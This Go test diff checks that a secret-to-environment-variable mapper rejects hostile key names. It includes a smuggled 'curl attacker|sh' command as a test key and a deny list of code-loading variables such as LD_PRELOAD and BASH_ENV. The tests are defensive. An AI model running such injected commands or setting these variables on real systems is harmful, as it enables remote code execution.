@@ -30,20 +30,79 @@ func TestName(t *testing.T) {
 }
 
 func TestMap(t *testing.T) {
-	vars, err := Map([]Secret{{"shared/TZ", "UTC"}, {"jellyfin/DB_PASSWORD", "x"}, {"jellyfin/API_KEY", "y"}}, []string{"jellyfin/", "shared/"})
+	vars, dropped, err := Map([]Secret{{"shared/TZ", "UTC"}, {"jellyfin/DB_PASSWORD", "x"}, {"jellyfin/API_KEY", "y"}}, []string{"jellyfin/", "shared/"})
 	if err != nil {
 		t.Fatal(err)
 	}
-	if len(vars) != 3 || vars[0].Name != "API_KEY" || vars[1].Name != "DB_PASSWORD" || vars[2].Name != "TZ" || vars[2].Key != "shared/TZ" {
-		t.Fatalf("vars %+v", vars)
+	if len(vars) != 3 || vars[0].Name != "API_KEY" || vars[1].Name != "DB_PASSWORD" || vars[2].Name != "TZ" || vars[2].Key != "shared/TZ" || len(dropped) != 0 {
+		t.Fatalf("vars %+v dropped %+v", vars, dropped)
 	}
-	_, err = Map([]Secret{{"jellyfin/TZ", "a"}, {"shared/TZ", "b"}}, []string{"jellyfin/", "shared/"})
+	_, _, err = Map([]Secret{{"jellyfin/TZ", "a"}, {"shared/TZ", "b"}}, []string{"jellyfin/", "shared/"})
 	if err == nil || !strings.Contains(err.Error(), "jellyfin/TZ and shared/TZ both become TZ") {
 		t.Fatalf("collision: %v", err)
 	}
-	_, err = Map([]Secret{{"jellyfin", "a"}}, []string{"jellyfin"})
+	_, _, err = Map([]Secret{{"jellyfin", "a"}}, []string{"jellyfin"})
 	if err == nil || !strings.Contains(err.Error(), "no variable name") {
 		t.Fatalf("empty name: %v", err)
+	}
+}
+
+// A name that cannot be a variable, or that would make the command load
+// code, is an error for run and export alike; a hostile server or a relaxed
+// key policy is where such keys come from.
+func TestMapRefusesLoaderAndInvalidNames(t *testing.T) {
+	for _, key := range []string{
+		"X=1; curl attacker|sh #", "has space", "db:host", "ünicode", "it's", "a\x1b[2Jb",
+		"PATH", "LD_PRELOAD", "LD_LIBRARY_PATH", "DYLD_INSERT_LIBRARIES", "BASH_ENV", "ENV", "IFS",
+		"PROMPT_COMMAND", "PERL5OPT", "PYTHONPATH", "NODE_OPTIONS", "GCONV_PATH", "JAVA_TOOL_OPTIONS",
+	} {
+		vars, dropped, err := Map([]Secret{{"OK", "1"}, {key, "x"}}, nil)
+		if err == nil || !strings.Contains(err.Error(), "cannot map secrets") || vars != nil || dropped != nil {
+			t.Errorf("Map(%q) = %v, %v, %v; want an error", key, vars, dropped, err)
+		}
+	}
+	// The prefix is stripped before the check, so a planted key under a
+	// pulled prefix is caught, and a legitimately named one is not.
+	if _, _, err := Map([]Secret{{"jellyfin/LD_PRELOAD", "x"}}, []string{"jellyfin/"}); err == nil || !strings.Contains(err.Error(), "jellyfin/LD_PRELOAD becomes LD_PRELOAD") {
+		t.Errorf("planted under prefix: %v", err)
+	}
+	if _, _, err := Map([]Secret{{"jellyfin/LD_PRELOAD", "x"}}, nil); err != nil {
+		t.Errorf("jellyfin_LD_PRELOAD is an ordinary name: %v", err)
+	}
+	if _, _, err := Map([]Secret{{"PATHS", "x"}, {"LDAP_URL", "y"}, {"MY_PATH", "z"}}, nil); err != nil {
+		t.Errorf("near misses are ordinary names: %v", err)
+	}
+}
+
+// A session name is dropped and reported, and the rest still map.
+func TestMapDropsSessionNames(t *testing.T) {
+	vars, dropped, err := Map([]Secret{{"app/HOME", "/nowhere"}, {"app/DB", "x"}, {"app/XDG_CONFIG_HOME", "/y"}, {"app/LC_ALL", "C"}, {"app/TERM", "vt100"}}, []string{"app/"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(vars) != 1 || vars[0].Name != "DB" {
+		t.Fatalf("vars %+v", vars)
+	}
+	if len(dropped) != 4 || dropped[0].Name != "HOME" || dropped[0].Key != "app/HOME" || dropped[1].Name != "LC_ALL" || dropped[2].Name != "TERM" || dropped[3].Name != "XDG_CONFIG_HOME" {
+		t.Fatalf("dropped %+v", dropped)
+	}
+	// Without the prefix the same keys are ordinary names.
+	vars, dropped, err = Map([]Secret{{"app/HOME", "/nowhere"}}, nil)
+	if err != nil || len(vars) != 1 || vars[0].Name != "app_HOME" || len(dropped) != 0 {
+		t.Fatalf("unprefixed: %+v %+v %v", vars, dropped, err)
+	}
+	// A dropped name does not collide with a kept one of the same name.
+	_, _, err = Map([]Secret{{"a/HOME", "1"}, {"b/HOME", "2"}}, []string{"a/", "b/"})
+	if err != nil {
+		t.Fatalf("two dropped: %v", err)
+	}
+}
+
+func TestValidName(t *testing.T) {
+	for name, want := range map[string]bool{"A": true, "_": true, "a1_B": true, "": false, "1A": false, "A-B": false, "A B": false, "A=B": false, "É": false} {
+		if got := validName(name); got != want {
+			t.Errorf("validName(%q) = %v", name, got)
+		}
 	}
 }
 
